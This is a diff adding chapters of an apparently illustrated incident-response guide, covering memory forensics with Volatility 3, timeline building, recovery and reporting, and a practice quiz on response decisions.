+      <path d="M288.0 208.0L337.0 208.0M330.0 204.2L337.0 208.0M330.0 211.8L337.0 208.0" class="k nf lr"/>
+      <rect x="250" y="20" width="214" height="134" rx="6" class="k fpa"/>
+      <text x="262" y="41" class="lbl">Only in memory</text>
+      <text x="262" y="59" class="sm">decrypted commands</text>
+      <text x="262" y="77" class="sm">injected code</text>
+      <text x="262" y="95" class="sm">passwords and keys</text>
+      <text x="262" y="113" class="sm">open connections</text>
+      <text x="262" y="131" class="sm">deleted programs</text>
+      <rect x="16" y="250" width="448" height="114" rx="6" class="k s2"/>
+      <text x="28" y="271" class="lbl">Things that look wrong</text>
+      <text x="28" y="289" class="sm">Office starting PowerShell or cmd</text>
+      <text x="28" y="307" class="sm">svchost.exe whose parent is not services.exe</text>
+      <text x="28" y="325" class="sm">a name that's nearly right: scvhost.exe, lsasss.exe</text>
+      <text x="28" y="343" class="sm">memory marked read + write + execute</text>
+    </svg>
+    <div class="caption">PLATE 7 — Malware can avoid the disk, but it can't run without memory.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 7 · Fileless attacks</div>
+    <h2>Reading memory with Volatility 3</h2>
+    <p>Some malware never saves a file. The memory image may be your only copy.</p>
+<pre><span class="p">$</span> vol -f fin07.raw windows.info
+<span class="p">$</span> vol -f fin07.raw windows.pstree          <span class="c"># who started whom</span>
+<span class="p">$</span> vol -f fin07.raw windows.cmdline         <span class="c"># full commands</span>
+<span class="p">$</span> vol -f fin07.raw windows.netscan         <span class="c"># connections, even closed ones</span>
+<span class="p">$</span> vol -f fin07.raw windows.malfind         <span class="c"># possible injected code</span>
+<span class="p">$</span> vol -f fin07.raw windows.dumpfiles --pid 4312</pre>
+    <h3>A good order</h3>
+    <ol><li><b>pstree</b>: find a strange parent or a misspelled name.</li><li><b>cmdline</b>: what was it told to do?</li><li><b>netscan</b>: whom is it talking to?</li><li><b>malfind</b>: is code hiding inside a normal process?</li><li><b>Dump and hash</b>: compare with threat intelligence, and scan with <b>YARA</b>.</li></ol>
+    <dl class="terms"><dt>Injection</dt><dd>malicious code running inside a trusted process</dd><dt>Hollowing</dt><dd>start a real program, empty it, fill it with malware</dd><dt>LSASS</dt><dd>the process that holds credentials; reading it is a big red flag</dd></dl>
+    <div class="trap"><b>Watch out</b><p><code>malfind</code> shows <strong>candidates</strong>. Browsers, .NET programs and security tools create the same kind of memory for good reasons. Check before you accuse.</p></div>
+    <div class="scen"><b class="h">Try it now</b><p>Download a practice memory image from the Volatility Foundation's sample list or MemLabs, and find the odd process.</p></div>
+  </div>
+</section>
+
+<!-- THE TIMELINE -->
+<section class="spread" id="timeline" data-name="The Timeline">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="Events from email, laptop, file server and firewall placed on one line of time in UTC">
+      <path d="M30 180H450" class="k nf"/>
+      <rect x="16" y="40" width="100" height="54" rx="6" class="k fm"/>
+      <text x="66" y="63.5" text-anchor="middle" class="lbl" style="fill:#152430">02:13</text>
+      <text x="66" y="79.5" text-anchor="middle" class="sm" style="fill:#152430">invoice opened</text>
+      <rect x="130" y="40" width="100" height="54" rx="6" class="k fr"/>
+      <text x="180" y="63.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">02:14</text>
+      <text x="180" y="79.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">PowerShell</text>
+      <rect x="244" y="40" width="100" height="54" rx="6" class="k fr"/>
+      <text x="294" y="63.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">02:16</text>
+      <text x="294" y="79.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">FILE01 logon</text>
+      <rect x="358" y="40" width="106" height="54" rx="6" class="k fv"/>
+      <text x="411" y="63.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">02:19</text>
+      <text x="411" y="79.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">180 MB out</text>
+      <path d="M66 94V180" class="k nf"/>
+      <path d="M180 94V180" class="k nf"/>
+      <path d="M294 94V180" class="k nf"/>
+      <path d="M411 94V180" class="k nf"/>
+      <circle cx="66" cy="180" r="7" class="k fm"/>
+      <circle cx="180" cy="180" r="7" class="k fr"/>
+      <circle cx="294" cy="180" r="7" class="k fr"/>
+      <circle cx="411" cy="180" r="7" class="k fv"/>
+      <text x="66" y="206" text-anchor="middle" class="sm">email log</text>
+      <text x="180" y="206" text-anchor="middle" class="sm">EDR</text>
+      <text x="294" y="206" text-anchor="middle" class="sm">event log</text>
+      <text x="411" y="206" text-anchor="middle" class="sm">firewall</text>
+      <rect x="16" y="226" width="448" height="74" rx="6" class="k s1"/>
+      <text x="28" y="247" class="lbl">In MITRE ATT&amp;CK words</text>
+      <text x="28" y="265" class="sm">T1566 phishing · T1059.001 PowerShell</text>
+      <text x="28" y="283" class="sm">T1021.002 SMB · T1041 exfiltration over C2</text>
+      <rect x="16" y="312" width="448" height="56" rx="6" class="k s2"/>
+      <text x="28" y="333" class="lbl">Three quiet minutes</text>
+      <text x="28" y="351" class="sm">what happened between 02:16 and 02:19? Look there next</text>
+    </svg>
+    <div class="caption">PLATE 8 — Four logs, one line, one clock. The gaps tell you where to dig.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 8 · Putting it together</div>
+    <h2>Build one timeline</h2>
+    <p>One log shows one moment. Put them <b>together in time order</b> and the story appears.</p>
+    <ol><li>Convert everything to <b>UTC</b> and note each clock's error.</li><li>Write one row per event: time, source, machine, user, what happened, how sure you are.</li><li>Mark the first bad event (<b>patient zero</b>) and the last.</li><li>Look for gaps, then collect more evidence to fill them.</li><li>Take each new clue (hash, address, account) and search <b>every</b> machine for it.</li></ol>
+    <h3>Tools</h3>
+<pre><span class="p">$</span> log2timeline.py --storage-file case.plaso case-041.dd
+<span class="p">$</span> psort.py -o l2tcsv -w timeline.csv case.plaso</pre>
+    <p><b>Timesketch</b> lets a team tag and discuss the same timeline. A spreadsheet is fine for small cases.</p>
+    <h3>Which clues last?</h3>
+    <dl class="terms"><dt>Hash</dt><dd>easy for an attacker to change</dd><dt>IP, domain</dt><dd>a little harder</dd><dt>Tools</dt><dd>annoying to replace</dd><dt>Behaviour</dt><dd>hardest of all, so write detections for <b>behaviour</b></dd></dl>
+    <p>This idea is called the <b>Pyramid of Pain</b>.</p>
+    <dl class="terms"><dt>Dwell time</dt><dd>from first entry to detection</dd><dt>Root cause</dt><dd>the weakness, not the malware: "macros from the internet were allowed"</dd></dl>
+    <div class="trap"><b>Watch out</b><p>Attackers can change file dates (<strong>timestomping</strong>). On NTFS compare <code>$STANDARD_INFORMATION</code> with <code>$FILE_NAME</code>; if they disagree, look closer.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"First access 02:13 by phishing, data left at 02:19, and we isolated the laptop at 02:21."</p></div>
+  </div>
+</section>
+
+<!-- RECOVER & REPORT -->
+<section class="spread" id="report" data-name="Recover &amp; Report">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="Clean rebuild, restore, monitor and report, with bars for detection and recovery time">
+      <rect x="16" y="24" width="100" height="56" rx="6" class="k fc"/>
+      <text x="66" y="48.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Rebuild</text>
+      <text x="66" y="64.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">clean image</text>
+      <rect x="132" y="24" width="100" height="56" rx="6" class="k fg"/>
+      <text x="182" y="48.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Restore</text>
+      <text x="182" y="64.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">tested backup</text>
+      <rect x="248" y="24" width="100" height="56" rx="6" class="k fm"/>
+      <text x="298" y="48.5" text-anchor="middle" class="lbl" style="fill:#152430">Patch</text>
+      <text x="298" y="64.5" text-anchor="middle" class="sm" style="fill:#152430">the way in</text>
+      <rect x="364" y="24" width="100" height="56" rx="6" class="k fv"/>
+      <text x="414" y="48.5" text-anchor="middle" class="lbl" style="fill:var(--leaf)">Watch</text>
+      <text x="414" y="64.5" text-anchor="middle" class="sm" style="fill:var(--leaf)">30+ days</text>
+      <path d="M116.0 52.0L129.0 52.0M122.0 48.2L129.0 52.0M122.0 55.8L129.0 52.0" class="k nf flow"/>
+      <path d="M232.0 52.0L245.0 52.0M238.0 48.2L245.0 52.0M238.0 55.8L245.0 52.0" class="k nf flow"/>
+      <path d="M348.0 52.0L361.0 52.0M354.0 48.2L361.0 52.0M354.0 55.8L361.0 52.0" class="k nf flow"/>
+      <rect x="16" y="104" width="448" height="116" rx="6" class="k fpa"/>
+      <text x="28" y="125" class="lbl">Page one of the report</text>
+      <text x="28" y="143" xml:space="preserve" class="sm">What   one laptop and one file share, phishing</text>
+      <text x="28" y="161" class="sm">Impact 180 MB of finance files were taken</text>
+      <text x="28" y="179" xml:space="preserve" class="sm">Now    contained 02:21, clean 14:00</text>
+      <text x="28" y="197" xml:space="preserve" class="sm">Next   block macros, add phishing-resistant MFA</text>
+      <text x="240" y="248" text-anchor="middle" class="lbl">Measure it</text>
+      <text x="150" y="274" text-anchor="end" class="sm">time to detect</text>
+      <text x="150" y="300" text-anchor="end" class="sm">time to contain</text>
+      <text x="150" y="326" text-anchor="end" class="sm">time to recover</text>
+      <rect x="164" y="262" width="14" height="16" rx="3" class="k fg"/>
+      <rect x="164" y="288" width="60" height="16" rx="3" class="k fm"/>
+      <rect x="164" y="314" width="280" height="16" rx="3" class="k fr"/>
+      <text x="240" y="360" text-anchor="middle" class="sm">1 minute · 7 minutes · 11 hours 46 minutes</text>
+    </svg>
+    <div class="caption">PLATE 9 — The machine is fixed on Tuesday. The company is fixed when page one is acted on.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 9 · Closing the case</div>
+    <h2>Recover, report, improve</h2>
+    <h3>Recover in a safe order</h3>
+    <ol><li><b>Rebuild</b> from a clean image. Don't "clean" a badly infected machine and hope.</li><li>Restore data from a backup made <b>before</b> first access, and scan it.</li><li>Fix the way in. Reset every credential that was exposed.</li><li>Reconnect in stages and watch the old clues for at least 30 days.</li></ol>
+    <h3>Write for three readers</h3>
+    <dl class="terms"><dt>Page 1</dt><dd>leaders: what happened, impact, risk now, decisions needed. No jargon</dd><dt>Middle</dt><dd>technical teams: timeline, scope, evidence, root cause</dd><dt>Appendix</dt><dd>hashes, addresses, custody forms, tool versions</dd></dl>
+    <p>Separate <b>what you know</b>, <b>what you believe</b> and <b>what you don't know</b>.</p>
+    <h3>Clocks that may be ticking</h3>
+    <div class="tbl"><table><tr><th>Rule</th><th>Deadline</th></tr><tr><td>GDPR</td><td>regulator within 72 hours of becoming aware, if people's data is at risk</td></tr><tr><td>US SEC, public companies</td><td>Form 8-K within 4 business days of deciding it is material</td></tr><tr><td>Contracts, cyber insurance</td><td>often 24 to 72 hours; read yours now</td></tr></table></div>
+    <p>These are pointers, not legal advice. Your lawyers decide.</p>
+    <h3>The blameless review</h3>
+    <ul><li>What worked? What slowed us down?</li><li>What would have caught it a step earlier?</li><li>Three actions at most, each with an owner and a date.</li></ul>
+    <div class="trap"><b>Watch out</b><p>"Human error" isn't a root cause. Ask why one click was enough to reach the finance share.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"Here is what we know, what we don't know yet, and what I need you to decide today."</p></div>
+  </div>
+</section>
+
+<!-- PRACTICE -->
+<section class="spread wide" id="practice" data-name="Practice">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 10 · Practice</div>
+    <h2>Eight decisions from real incidents</h2>
+    <p>In each one, two answers sound sensible. Pick the one that protects both the company and the evidence.</p>
+    <ul class="quiz">
+<li><div class="q">A laptop is running unknown malware. What do you do first?</div><ol><li>Reinstall Windows</li><li>Email the user</li><li>Switch it off</li><li>Isolate it from the network and leave it on</li></ol><details><summary>Show answer</summary><p><b>D.</b> Isolation stops the damage, and staying on keeps memory and connections available as evidence.</p></details></li>
+<li><div class="q">Which should you collect first?</div><ol><li>Memory</li><li>Printed logs</li><li>Last night's backup</li><li>The hard disk</li></ol><details><summary>Show answer</summary><p><b>A.</b> Memory vanishes when the power goes. This is the order of volatility.</p></details></li>
+<li><div class="q">The hash of your disk image differs from the hash of the original. What does it mean?</div><ol><li>The copy is not identical, so its value as evidence is in doubt</li><li>Nothing; hashes vary</li><li>The disk is encrypted</li><li>The image is compressed</li></ol><details><summary>Show answer</summary><p><b>A.</b> Identical data always gives the same hash. Document the difference and image again. (Bad sectors can also cause this.)</p></details></li>
+<li><div class="q">You reset a phished user's password, but the attacker keeps reading their mail. Why?</div><ol><li>DNS is cached</li><li>MFA is slow</li><li>Existing sessions, tokens or forwarding rules still work</li><li>The password was too short</li></ol><details><summary>Show answer</summary><p><b>C.</b> Revoke sessions and check mail rules, MFA devices and app consents.</p></details></li>
+<li><div class="q">Word starts powershell.exe with an encoded command. What is this most like?</div><ol><li>A backup job</li><li>A Windows update</li><li>A malicious macro running code</li><li>A printer problem</li></ol><details><summary>Show answer</summary><p><b>C.</b> Office programs rarely have a good reason to start PowerShell. Decode the command and isolate the machine.</p></details></li>
+<li><div class="q">You find one back door and delete it at once. What is the risk?</div><ol><li>The disk fills up</li><li>The report gets longer</li><li>None</li><li>The attacker is warned and uses another way in</li></ol><details><summary>Show answer</summary><p><b>D.</b> Understand the full scope first, then remove everything in one coordinated step, unless active damage forces you to act.</p></details></li>
+<li><div class="q">Security event 4624 with logon type 10 means what?</div><ol><li>The log was cleared</li><li>A service started</li><li>A successful Remote Desktop sign-in</li><li>A failed local sign-in</li></ol><details><summary>Show answer</summary><p><b>C.</b> 4624 is a success and type 10 is remote interactive, which is RDP.</p></details></li>
+<li><div class="q">Which is the best root cause statement?</div><ol><li>The malware was advanced</li><li>The user clicked a bad link</li><li>Macros from the internet were allowed and one account could read every finance file</li><li>The antivirus failed</li></ol><details><summary>Show answer</summary><p><b>C.</b> It names conditions you can change. The others describe events or blame people.</p></details></li>
+    </ul>
+  </div>
+</section>
